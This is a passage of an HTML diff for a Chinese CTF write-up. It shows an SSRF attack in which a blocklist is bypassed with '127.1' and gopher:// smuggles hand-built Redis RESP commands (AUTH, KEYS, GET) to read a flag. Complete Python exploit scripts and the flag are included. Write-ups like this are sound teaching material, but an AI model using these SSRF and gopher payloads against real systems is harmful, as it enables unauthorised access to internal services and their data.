-</span><span id="__span-46-3"><a id="__codelineno-46-3" name="__codelineno-46-3" href="#__codelineno-46-3"></a><span class="w">  </span><span class="p">.</span><span class="nx">then</span><span class="p">(</span><span class="kd">function</span><span class="p">(</span><span class="nx">o</span><span class="p">){</span>
-</span><span id="__span-46-4"><a id="__codelineno-46-4" name="__codelineno-46-4" href="#__codelineno-46-4"></a><span class="w">    </span><span class="kd">var</span><span class="w"> </span><span class="nx">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">o</span><span class="p">.</span><span class="nx">j</span><span class="p">;</span>
-</span><span id="__span-46-5"><a id="__codelineno-46-5" name="__codelineno-46-5" href="#__codelineno-46-5"></a><span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">o</span><span class="p">.</span><span class="nx">s</span><span class="w"> </span><span class="o">!==</span><span class="w"> </span><span class="mf">200</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">oh</span><span class="p">.</span><span class="nx">textContent</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">'受阻'</span><span class="p">;</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="nx">render</span><span class="w"> </span><span class="nx">error</span><span class="w"> </span><span class="p">}</span>
+<div class="language-javascript highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a><span class="nx">fetch</span><span class="p">(</span><span class="s1">'/api/preview?url='</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nb">encodeURIComponent</span><span class="p">(</span><span class="nx">url</span><span class="p">))</span>
+</span><span id="__span-31-2"><a id="__codelineno-31-2" name="__codelineno-31-2" href="#__codelineno-31-2"></a><span class="w">  </span><span class="p">.</span><span class="nx">then</span><span class="p">(</span><span class="nx">r</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="nx">r</span><span class="p">.</span><span class="nx">json</span><span class="p">().</span><span class="nx">then</span><span class="p">(</span><span class="nx">j</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="p">({</span><span class="nx">s</span><span class="o">:</span><span class="w"> </span><span class="nx">r</span><span class="p">.</span><span class="nx">status</span><span class="p">,</span><span class="w"> </span><span class="nx">j</span><span class="p">})))</span>
+</span><span id="__span-31-3"><a id="__codelineno-31-3" name="__codelineno-31-3" href="#__codelineno-31-3"></a><span class="w">  </span><span class="p">.</span><span class="nx">then</span><span class="p">(</span><span class="kd">function</span><span class="p">(</span><span class="nx">o</span><span class="p">){</span>
+</span><span id="__span-31-4"><a id="__codelineno-31-4" name="__codelineno-31-4" href="#__codelineno-31-4"></a><span class="w">    </span><span class="kd">var</span><span class="w"> </span><span class="nx">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">o</span><span class="p">.</span><span class="nx">j</span><span class="p">;</span>
+</span><span id="__span-31-5"><a id="__codelineno-31-5" name="__codelineno-31-5" href="#__codelineno-31-5"></a><span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">o</span><span class="p">.</span><span class="nx">s</span><span class="w"> </span><span class="o">!==</span><span class="w"> </span><span class="mf">200</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">oh</span><span class="p">.</span><span class="nx">textContent</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">'受阻'</span><span class="p">;</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="nx">render</span><span class="w"> </span><span class="nx">error</span><span class="w"> </span><span class="p">}</span>
 </span></code></pre></div>
 <p><strong>服务端去请求你给的 url，把结果原样返回。</strong></p>
 <p><strong>试 <code>http://127.0.0.1:6379/</code> → 被挡。</strong>说明有黑名单，但拦的只是 <code>127.0.0.1</code> 这个<strong>字符串</strong>。</p>
 <p><strong>换成 <code>127.1</code> 就能过</strong>——前缀里没有 <code>127.0.0.1</code>，但 Linux 会把它解析成本机。</p>
 <h4 id="step-2"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-2">Step 2：找内网有什么</a></h4>
 <p><strong>dirsearch 扫出一个 <code>robots.txt</code>：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a>Disallow: /static/ledger.txt
+<div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>Disallow: /static/ledger.txt
 </span></code></pre></div>
 <p><strong><code>/static/ledger.txt</code> 是「荣国府 库房账目（残卷）」，末尾藏了一行：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a>—— 账尾有小字一行 ——
-</span><span id="__span-48-2"><a id="__codelineno-48-2" name="__codelineno-48-2" href="#__codelineno-48-2"></a>内库钥语，仍用旧例：hengwuyuan
-</span><span id="__span-48-3"><a id="__codelineno-48-3" name="__codelineno-48-3" href="#__codelineno-48-3"></a>（掌钥者切记，勿与外人言）
+<div class="language-text highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a>—— 账尾有小字一行 ——
+</span><span id="__span-33-2"><a id="__codelineno-33-2" name="__codelineno-33-2" href="#__codelineno-33-2"></a>内库钥语，仍用旧例：hengwuyuan
+</span><span id="__span-33-3"><a id="__codelineno-33-3" name="__codelineno-33-3" href="#__codelineno-33-3"></a>（掌钥者切记，勿与外人言）
 </span></code></pre></div>
 <p><strong>“内库”+“钥语”= 内网服务要密码。</strong>结合页面 hint 里的 <code>gopher://</code> 和常见的内网服务，指向 <strong>Redis（6379）</strong>。</p>
 <h4 id="step-3-gopher"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-3-gopher">Step 3：为什么必须是 gopher</a></h4>
@@ -3835,51 +4062,51 @@
 <p><strong><code>gopher://</code> 能把 <code>_</code> 后面的字节原样发进 TCP 连接——所以能直接手写 RESP 报文。</strong></p>
 <h4 id="step-4"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-4">Step 4：先认证，再列键</a></h4>
 <p><strong>Redis 的 RESP 是「先声明参数个数，再逐个给长度和内容」：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a>*2\r\n            ← 这一条命令有 2 个参数
-</span><span id="__span-49-2"><a id="__codelineno-49-2" name="__codelineno-49-2" href="#__codelineno-49-2"></a>$4\r\nAUTH\r\n    ← 第 1 个参数 4 字节：AUTH
-</span><span id="__span-49-3"><a id="__codelineno-49-3" name="__codelineno-49-3" href="#__codelineno-49-3"></a>$10\r\nhengwuyuan\r\n  ← 第 2 个参数 10 字节：hengwuyuan
-</span><span id="__span-49-4"><a id="__codelineno-49-4" name="__codelineno-49-4" href="#__codelineno-49-4"></a>*2\r\n$4\r\nKEYS\r\n$1\r\n*\r\n   ← KEYS *
+<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>*2\r\n            ← 这一条命令有 2 个参数
+</span><span id="__span-34-2"><a id="__codelineno-34-2" name="__codelineno-34-2" href="#__codelineno-34-2"></a>$4\r\nAUTH\r\n    ← 第 1 个参数 4 字节：AUTH
+</span><span id="__span-34-3"><a id="__codelineno-34-3" name="__codelineno-34-3" href="#__codelineno-34-3"></a>$10\r\nhengwuyuan\r\n  ← 第 2 个参数 10 字节：hengwuyuan
+</span><span id="__span-34-4"><a id="__codelineno-34-4" name="__codelineno-34-4" href="#__codelineno-34-4"></a>*2\r\n$4\r\nKEYS\r\n$1\r\n*\r\n   ← KEYS *
 </span></code></pre></div>
 <p><strong>完整 payload：</strong></p>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
-</span><span id="__span-50-2"><a id="__codelineno-50-2" name="__codelineno-50-2" href="#__codelineno-50-2"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">KEYS</span><span class="se">\r\n</span><span class="s2">$1</span><span class="se">\r\n</span><span class="s2">*</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
+</span><span id="__span-35-2"><a id="__codelineno-35-2" name="__codelineno-35-2" href="#__codelineno-35-2"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">KEYS</span><span class="se">\r\n</span><span class="s2">$1</span><span class="se">\r\n</span><span class="s2">*</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
 </span></code></pre></div>
 <p><strong>然后编码成 gopher 链接：</strong></p>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-51-1"><a id="__codelineno-51-1" name="__codelineno-51-1" href="#__codelineno-51-1"></a><span class="n">payload</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="o">.</span><span class="n">decode</span><span class="p">(),</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">)</span>
-</span><span id="__span-51-2"><a id="__codelineno-51-2" name="__codelineno-51-2" href="#__codelineno-51-2"></a><span class="n">gopher</span>  <span class="o">=</span> <span class="s2">"gopher://127.1:6379/_"</span> <span class="o">+</span> <span class="n">payload</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a><span class="n">payload</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="o">.</span><span class="n">decode</span><span class="p">(),</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">)</span>
+</span><span id="__span-36-2"><a id="__codelineno-36-2" name="__codelineno-36-2" href="#__codelineno-36-2"></a><span class="n">gopher</span>  <span class="o">=</span> <span class="s2">"gopher://127.1:6379/_"</span> <span class="o">+</span> <span class="n">payload</span>
 </span></code></pre></div>
 <h4 id="step-5"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-5">Step 5：两层编码，别搞混</a></h4>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-52-1"><a id="__codelineno-52-1" name="__codelineno-52-1" href="#__codelineno-52-1"></a><span class="n">api</span> <span class="o">=</span> <span class="s2">"http://</span><span class="si">%s</span><span class="s2">/api/preview?url=</span><span class="si">%s</span><span class="s2">"</span> <span class="o">%</span> <span class="p">(</span><span class="n">SITE</span><span class="p">,</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">gopher</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">))</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a><span class="n">api</span> <span class="o">=</span> <span class="s2">"http://</span><span class="si">%s</span><span class="s2">/api/preview?url=</span><span class="si">%s</span><span class="s2">"</span> <span class="o">%</span> <span class="p">(</span><span class="n">SITE</span><span class="p">,</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">gopher</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">))</span>
 </span></code></pre></div>
 <p><strong>第一层：把 RESP 报文（含 <code>\r\n</code>）编码，放进 gopher 的路径里。</strong>
 <strong>第二层：把整条 gopher URL 再编码，放进 <code>url=</code> 参数里。</strong></p>
 <p><strong>少一层，<code>\r\n</code> 就会被 HTTP 层吃掉，Redis 收到的就是一堆错乱的字节。</strong></p>
 <h4 id="step-6"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-6">Step 6：看返回</a></h4>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-53-1"><a id="__codelineno-53-1" name="__codelineno-53-1" href="#__codelineno-53-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">urllib.request</span><span class="o">,</span><span class="w"> </span><span class="nn">urllib.parse</span><span class="o">,</span><span class="w"> </span><span class="nn">json</span>
-</span><span id="__span-53-2"><a id="__codelineno-53-2" name="__codelineno-53-2" href="#__codelineno-53-2"></a>
-</span><span id="__span-53-3"><a id="__codelineno-53-3" name="__codelineno-53-3" href="#__codelineno-53-3"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
-</span><span id="__span-53-4"><a id="__codelineno-53-4" name="__codelineno-53-4" href="#__codelineno-53-4"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">KEYS</span><span class="se">\r\n</span><span class="s2">$1</span><span class="se">\r\n</span><span class="s2">*</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
-</span><span id="__span-53-5"><a id="__codelineno-53-5" name="__codelineno-53-5" href="#__codelineno-53-5"></a><span class="n">payload</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="o">.</span><span class="n">decode</span><span class="p">(),</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">)</span>
-</span><span id="__span-53-6"><a id="__codelineno-53-6" name="__codelineno-53-6" href="#__codelineno-53-6"></a><span class="n">gopher</span> <span class="o">=</span> <span class="s2">"gopher://127.1:6379/_"</span> <span class="o">+</span> <span class="n">payload</span>
-</span><span id="__span-53-7"><a id="__codelineno-53-7" name="__codelineno-53-7" href="#__codelineno-53-7"></a><span class="n">SITE</span> <span class="o">=</span> <span class="s2">"80-759cdb57-54e7-4195-86c5-6044ad5743df.challenge.ctfplus.cn/"</span>
-</span><span id="__span-53-8"><a id="__codelineno-53-8" name="__codelineno-53-8" href="#__codelineno-53-8"></a><span class="n">api</span> <span class="o">=</span> <span class="s2">"http://</span><span class="si">%s</span><span class="s2">api/preview?url=</span><span class="si">%s</span><span class="s2">"</span> <span class="o">%</span> <span class="p">(</span><span class="n">SITE</span><span class="p">,</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">gopher</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">))</span>
-</span><span id="__span-53-9"><a id="__codelineno-53-9" name="__codelineno-53-9" href="#__codelineno-53-9"></a><span class="n">raw</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">urlopen</span><span class="p">(</span><span class="n">api</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">40</span><span class="p">)</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
-</span><span id="__span-53-10"><a id="__codelineno-53-10" name="__codelineno-53-10" href="#__codelineno-53-10"></a><span class="nb">print</span><span class="p">(</span><span class="n">json</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">raw</span><span class="p">))</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">urllib.request</span><span class="o">,</span><span class="w"> </span><span class="nn">urllib.parse</span><span class="o">,</span><span class="w"> </span><span class="nn">json</span>
+</span><span id="__span-38-2"><a id="__codelineno-38-2" name="__codelineno-38-2" href="#__codelineno-38-2"></a>
+</span><span id="__span-38-3"><a id="__codelineno-38-3" name="__codelineno-38-3" href="#__codelineno-38-3"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
+</span><span id="__span-38-4"><a id="__codelineno-38-4" name="__codelineno-38-4" href="#__codelineno-38-4"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">KEYS</span><span class="se">\r\n</span><span class="s2">$1</span><span class="se">\r\n</span><span class="s2">*</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
+</span><span id="__span-38-5"><a id="__codelineno-38-5" name="__codelineno-38-5" href="#__codelineno-38-5"></a><span class="n">payload</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="o">.</span><span class="n">decode</span><span class="p">(),</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">)</span>
+</span><span id="__span-38-6"><a id="__codelineno-38-6" name="__codelineno-38-6" href="#__codelineno-38-6"></a><span class="n">gopher</span> <span class="o">=</span> <span class="s2">"gopher://127.1:6379/_"</span> <span class="o">+</span> <span class="n">payload</span>
+</span><span id="__span-38-7"><a id="__codelineno-38-7" name="__codelineno-38-7" href="#__codelineno-38-7"></a><span class="n">SITE</span> <span class="o">=</span> <span class="s2">"80-759cdb57-54e7-4195-86c5-6044ad5743df.challenge.ctfplus.cn/"</span>
+</span><span id="__span-38-8"><a id="__codelineno-38-8" name="__codelineno-38-8" href="#__codelineno-38-8"></a><span class="n">api</span> <span class="o">=</span> <span class="s2">"http://</span><span class="si">%s</span><span class="s2">api/preview?url=</span><span class="si">%s</span><span class="s2">"</span> <span class="o">%</span> <span class="p">(</span><span class="n">SITE</span><span class="p">,</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">gopher</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">))</span>
+</span><span id="__span-38-9"><a id="__codelineno-38-9" name="__codelineno-38-9" href="#__codelineno-38-9"></a><span class="n">raw</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">urlopen</span><span class="p">(</span><span class="n">api</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">40</span><span class="p">)</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
+</span><span id="__span-38-10"><a id="__codelineno-38-10" name="__codelineno-38-10" href="#__codelineno-38-10"></a><span class="nb">print</span><span class="p">(</span><span class="n">json</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">raw</span><span class="p">))</span>
 </span></code></pre></div>
 <p><strong>返回的 body：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-54-1"><a id="__codelineno-54-1" name="__codelineno-54-1" href="#__codelineno-54-1"></a>+OK\r\n*1\r\n$4\r\nflag\r\n
+<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>+OK\r\n*1\r\n$4\r\nflag\r\n
 </span></code></pre></div>
 <p><strong>拆开看：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-55-1"><a id="__codelineno-55-1" name="__codelineno-55-1" href="#__codelineno-55-1"></a>+OK                AUTH 成功
-</span><span id="__span-55-2"><a id="__codelineno-55-2" name="__codelineno-55-2" href="#__codelineno-55-2"></a>*1                 只有一个键
-</span><span id="__span-55-3"><a id="__codelineno-55-3" name="__codelineno-55-3" href="#__codelineno-55-3"></a>$4 flag            键名是 flag
+<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>+OK                AUTH 成功
+</span><span id="__span-40-2"><a id="__codelineno-40-2" name="__codelineno-40-2" href="#__codelineno-40-2"></a>*1                 只有一个键
+</span><span id="__span-40-3"><a id="__codelineno-40-3" name="__codelineno-40-3" href="#__codelineno-40-3"></a>$4 flag            键名是 flag
 </span></code></pre></div>
 <h4 id="step-7"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-7">Step 7：读那个键</a></h4>
 <p><strong>把 <code>KEYS *</code> 换成 <code>GET flag</code>：</strong></p>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-56-1"><a id="__codelineno-56-1" name="__codelineno-56-1" href="#__codelineno-56-1"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
-</span><span id="__span-56-2"><a id="__codelineno-56-2" name="__codelineno-56-2" href="#__codelineno-56-2"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$3</span><span class="se">\r\n</span><span class="s2">GET</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">flag</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
+</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$3</span><span class="se">\r\n</span><span class="s2">GET</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">flag</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
 </span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-57-1"><a id="__codelineno-57-1" name="__codelineno-57-1" href="#__codelineno-57-1"></a>MYCTF{d0fa860f-a161-4617-b900-b1367e419d80}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a>MYCTF{d0fa860f-a161-4617-b900-b1367e419d80}
 </span></code></pre></div>
 <hr />
 <table>
@@ -3923,19 +4150,19 @@
 <hr />
 <details class="note">
 <summary>两个脚本</summary>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-58-1"><a id="__codelineno-58-1" name="__codelineno-58-1" href="#__codelineno-58-1"></a><span class="c1"># ① 列键</span>
-</span><span id="__span-58-2"><a id="__codelineno-58-2" name="__codelineno-58-2" href="#__codelineno-58-2"></a><span class="kn">import</span><span class="w"> </span><span class="nn">urllib.request</span><span class="o">,</span><span class="w"> </span><span class="nn">urllib.parse</span><span class="o">,</span><span class="w"> </span><span class="nn">json</span>
-</span><span id="__span-58-3"><a id="__codelineno-58-3" name="__codelineno-58-3" href="#__codelineno-58-3"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
-</span><span id="__span-58-4"><a id="__codelineno-58-4" name="__codelineno-58-4" href="#__codelineno-58-4"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">KEYS</span><span class="se">\r\n</span><span class="s2">$1</span><span class="se">\r\n</span><span class="s2">*</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
-</span><span id="__span-58-5"><a id="__codelineno-58-5" name="__codelineno-58-5" href="#__codelineno-58-5"></a><span class="n">payload</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="o">.</span><span class="n">decode</span><span class="p">(),</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">)</span>
-</span><span id="__span-58-6"><a id="__codelineno-58-6" name="__codelineno-58-6" href="#__codelineno-58-6"></a><span class="n">gopher</span> <span class="o">=</span> <span class="s2">"gopher://127.1:6379/_"</span> <span class="o">+</span> <span class="n">payload</span>
-</span><span id="__span-58-7"><a id="__codelineno-58-7" name="__codelineno-58-7" href="#__codelineno-58-7"></a><span class="n">SITE</span> <span class="o">=</span> <span class="s2">"80-759cdb57-54e7-4195-86c5-6044ad5743df.challenge.ctfplus.cn/"</span>
-</span><span id="__span-58-8"><a id="__codelineno-58-8" name="__codelineno-58-8" href="#__codelineno-58-8"></a><span class="n">api</span> <span class="o">=</span> <span class="s2">"http://</span><span class="si">%s</span><span class="s2">api/preview?url=</span><span class="si">%s</span><span class="s2">"</span> <span class="o">%</span> <span class="p">(</span><span class="n">SITE</span><span class="p">,</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">gopher</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">))</span>
-</span><span id="__span-58-9"><a id="__codelineno-58-9" name="__codelineno-58-9" href="#__codelineno-58-9"></a><span class="nb">print</span><span class="p">(</span><span class="n">json</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">urlopen</span><span class="p">(</span><span class="n">api</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">40</span><span class="p">)</span><span class="o">.</span><span class="n">read</span><span class="p">()))</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a><span class="c1"># ① 列键</span>
+</span><span id="__span-43-2"><a id="__codelineno-43-2" name="__codelineno-43-2" href="#__codelineno-43-2"></a><span class="kn">import</span><span class="w"> </span><span class="nn">urllib.request</span><span class="o">,</span><span class="w"> </span><span class="nn">urllib.parse</span><span class="o">,</span><span class="w"> </span><span class="nn">json</span>
+</span><span id="__span-43-3"><a id="__codelineno-43-3" name="__codelineno-43-3" href="#__codelineno-43-3"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
+</span><span id="__span-43-4"><a id="__codelineno-43-4" name="__codelineno-43-4" href="#__codelineno-43-4"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">KEYS</span><span class="se">\r\n</span><span class="s2">$1</span><span class="se">\r\n</span><span class="s2">*</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
+</span><span id="__span-43-5"><a id="__codelineno-43-5" name="__codelineno-43-5" href="#__codelineno-43-5"></a><span class="n">payload</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="o">.</span><span class="n">decode</span><span class="p">(),</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">)</span>
+</span><span id="__span-43-6"><a id="__codelineno-43-6" name="__codelineno-43-6" href="#__codelineno-43-6"></a><span class="n">gopher</span> <span class="o">=</span> <span class="s2">"gopher://127.1:6379/_"</span> <span class="o">+</span> <span class="n">payload</span>
